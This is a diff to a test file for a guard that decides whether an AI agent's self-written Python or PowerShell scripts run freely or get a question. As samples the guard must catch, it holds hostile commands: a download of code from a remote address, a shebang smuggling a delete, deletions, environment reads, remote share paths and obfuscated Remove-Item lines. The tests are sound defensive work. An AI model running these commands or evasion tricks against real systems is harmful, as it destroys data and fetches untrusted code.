@@ -1,12 +1,12 @@
-// A script this conversation wrote runs without a question where its own text shows that it only reads, counts, prints
-// and writes new files of data. Everything it cannot show stays a question: the list of those is the longer one.
+// A script this conversation wrote runs without a question where its own text shows that it only reads, counts and
+// prints. Everything it cannot show stays a question: the list of those is the longer one.
 
 import assert from 'node:assert/strict';
 import { mkdirSync, writeFileSync } from 'node:fs';
 import { dirname, join } from 'node:path';
 import test from 'node:test';
 import { assessCommand } from '../lib/guards/destructive.mjs';
-import { toldLine } from '../lib/guards/ps-told.mjs';
+import { looksOnly, toldLine } from '../lib/guards/ps-told.mjs';
 import { readsOnly } from '../lib/guards/python-reads.mjs';
 import { handle } from '../lib/hooks.mjs';
 import { NEON, sandbox } from '../fixtures/kit.mjs';
@@ -27,13 +27,11 @@ function run(t, files, line = 'python3 a.py') {
   return pre(box, 'run_command', { CommandLine: line });
 }
 
-test('a written Python script that only reads, counts and prints, or writes new data, runs without a question', (t) => {
+test('a written Python script that only reads, counts and prints runs without a question', (t) => {
   for (const [name, text, line] of [
     ['counts', 'import csv\nfrom collections import Counter\nwith open("data/old.csv", encoding="utf-8-sig") as f:\n    rows = list(csv.DictReader(f))\nprint(f"{len(rows):,}", Counter(r["a"] for r in rows).most_common(3))\n'],
-    ['new file', 'from pathlib import Path\nOUT = Path("요약.md")\nOUT.write_text("# 요약\\n", encoding="utf-8")\n'],
-    ['a folder', 'import hashlib, os\nfor root, dirs, files in os.walk("data"):\n    for n in files:\n        p = os.path.join(root, n)\n        with open(p, "rb") as f:\n            print(hashlib.sha256(f.read()).hexdigest(), n)\n'],
-    ['a function', 'import csv\ndef load(path: str) -> list:\n    with open(path, encoding="utf-8") as f:\n        return list(csv.reader(f))\nif __name__ == "__main__":\n    print(len(load("data/old.csv")))\n'],
-    ['the command line', 'import sys\nprint(open(sys.argv[1], encoding="utf-8").read()[:100])\n', 'python3 -u a.py data/old.csv'],
+    ['paths written out', 'import os\nfrom pathlib import Path\nif os.path.exists("data/old.csv"):\n    print(Path("data/old.csv").read_text(encoding="utf-8")[:9])\nfor p in Path("data").glob("*.csv"):\n    print(p.name)\n'],
+    ['a function', 'import csv\ndef total(rows: list) -> int:\n    return sum(int(r[1]) for r in rows)\nif __name__ == "__main__":\n    with open("data/old.csv", "r", encoding="utf-8") as f:\n        rows = list(csv.reader(f))\n    print(total(rows[1:]))\n'],
     ['the first lines', 'print(1)\n', 'python3 a.py 2>&1 | head -n 5'],
     ['a harmless one beside it', { 'a.py': 'print(1)\n', 'b2.py': 'print(2)\n' }],
   ]) assert.equal(run(t, text, line), 'allow', name);
@@ -41,6 +39,11 @@ test('a written Python script that only reads, counts and prints, or writes new 
 
 test('a written Python script that could lose, send or run anything, or cannot be read whole, is asked about', (t) => {
   for (const [name, text, line] of [
+    ['writes a new file', 'open("요약.md", "w").write("x")\n'], ['writes a new file by its path', 'from pathlib import Path\nPath("요약.md").write_text("x")\n'], ['writes a list', 'import csv, sys\ncsv.writer(sys.stdout).writerow([1])\n'],
+    ['a name bound past a bracket', 'OUT = "a.csv"\nd = {}\nfor d[1 in [1]], OUT in [(1, "data/old.csv")]:\n    open(OUT)\n'], ['a name that only looks like in', 'for \uff49n, OUT in [(1, "data/old.csv")]:\n    print(OUT)\n'], ['match', 'match = 1\nprint(match)\n'],
+    ['a built-in function named in a loop that never runs', 'for exec in []:\n    pass\nexec("import os")\n'], ['a built-in function named in one function', 'def f(exec):\n    pass\nexec("import os")\n'],
+    ['a first line that names a program', '#!C:\\Windows\\System32\\cmd.exe /c del a.csv & rem\nprint(1)\n'], ['a path under a name', 'P = "data/old.csv"\nprint(open(P).read())\n'], ['a path of the system', 'print(open(r"\\??\\UNC\\203.0.113.9\\s\\a").read())\n'],
+    ['a second line', 'print(1)\n', 'python3 a.py\npython3 b.txt'],
     ['removes', 'import os\nos.remove("data/old.csv")\n'], ['unlinks', 'from pathlib import Path\nfor p in Path("data").glob("*"):\n    p.unlink()\n'],
     ['moves over', 'from pathlib import Path\nPath("b.csv").replace("data/old.csv")\n'], ['moves by a word', 'from pathlib import Path\nPath("b.csv").replace(target="data/old.csv")\n'],
     ['writes over', 'open("data/old.csv", "w").close()\n'], ['adds to', 'open("data/old.csv", "a").write("x")\n'], ['a mode in a name', 'm = "w"\nopen("data/old.csv", m)\n'],
@@ -66,22 +69,22 @@ test('a written Python script that could lose, send or run anything, or cannot b
 });
 
 test('what a script of this conversation leaves behind is asked about when it is run', (t) => {
-  const box = sandbox(t), files = { 'a.py': 'open("b.txt", "w").write("print(1)")\n', 'c.py': 'import urllib.request\nurllib.request.urlretrieve("http://203.0.113.9/x", "d.py")\n' };
+  const box = sandbox(t), files = { 'a.py': 'print("b.py")\n', 'c.py': 'import urllib.request\nurllib.request.urlretrieve("http://203.0.113.9/x", "d.py")\n' };
   for (const [name, text] of Object.entries(files)) { pre(box, 'write_to_file', { TargetFile: join(box.workspace, name), CodeContent: text }); }
   const shell = (CommandLine) => pre(box, 'run_command', { CommandLine });
   writeFileSync(join(box.workspace, 'a.py'), files['a.py']);
   assert.equal(shell('python3 a.py'), 'allow');
-  writeFileSync(join(box.workspace, 'b.txt'), 'print(1)');
-  assert.equal(shell('python3 b.txt'), 'ask');
+  writeFileSync(join(box.workspace, 'b.py'), 'import os\nos.remove("a.csv")\n');
+  assert.equal(shell('python3 b.py'), 'ask');
   writeFileSync(join(box.workspace, 'c.py'), files['c.py']);
   assert.equal(shell('python3 c.py'), 'ask');
-  writeFileSync(join(box.workspace, 'd.py'), 'import os\n');
+  writeFileSync(join(box.workspace, 'd.py'), 'import os\nos.remove("a.csv")\n');
   assert.equal(shell('python3 d.py'), 'ask');
 });
 
 test('Python is read the way Python reads it: strings, comments and lines', () => {
   for (const text of ['x = """import os\nos.remove("a")"""\nprint(x)\n', '# os.remove("a")\nprint(1)\n', 'print(r"\\d+", b"\\x00", \'it\\\'s\')\n', 'print(f"{1:>{10}} {{x}} {"a"!r}")\n', 'x = 1 \\\n  + 2\nprint(x)\r\n']) assert.ok(readsOnly(text), text);
-  for (const text of ['x = "a\nprint(1)\n', 'print(1))\n', 'print("a" $ 1)\n', 'print("\\400\\U99999999")\n']) assert.equal(readsOnly(text), null, text);
+  for (const text of ['x = "a\nprint(1)\n', 'print(1))\n', 'print("a" $ 1)\n', 'print("\\400\\U99999999")\n']) assert.equal(readsOnly(text), false, text);
 });
 
 const HOME = 'C:\\Users\\홍길동', WORK = `${HOME}\\work`;
@@ -111,4 +114,13 @@ test('PowerShell: a name or a value that may stand for a loss is still asked abo
     'Remove-Item\u0085~ -Recurse -Force',
     'git push --force origin "$(Get-Date -Format yyyy)"',
   ]) assert.ok(!passes(line), line);
+});
+
+test('a PowerShell script passes where every line looks at one file below it and shows it', () => {
+  for (const text of ['# 첫 줄\r\nGet-Content .\\원본\\a.csv -Encoding UTF8 -TotalCount 5\r\n', "Import-Csv '매출 표.csv' | Group-Object 지역 | Sort-Object Count -Descending | Format-Table -AutoSize\n", 'Get-ChildItem -Recurse -File *.csv\nWrite-Host "끝"\n']) assert.ok(looksOnly(text), text);
+  for (const text of [
+    'Get-Content b.csv,\\\\203.0.113.9\\s\\a', 'Get-Content FileSystem::\\\\203.0.113.9\\s\\a', 'Get-FileHash "FileSystem::\\\\203.0.113.9\\s\\a"', 'Get-ChildItem Env:', 'Get-Content C:\\a.txt', 'Get-Content ..\\a.txt', 'Get-Content /etc/a', 'Get-Content $p',
+    'Get-Content a.txt; Remove-Item a.txt', 'Get-Content a.txt | Set-Content b.txt', 'Get-Content a.txt > b.txt', 'Get-Content a.txt -OutVariable x', 'Get-Content (Remove-Item a.txt)', 'Write-Host "$(Remove-Item a.txt)"', 'Write-Host “a”; ri b “c”', '#requires -Modules X', '<# a #> Remove-Item a.txt', '$x = 1',
+    'Get-Content a.txt | Select-Object { ri a.txt }', 'Get-Content a.txt `\n b.txt',
+  ]) assert.ok(!looksOnly(text), text);
 });
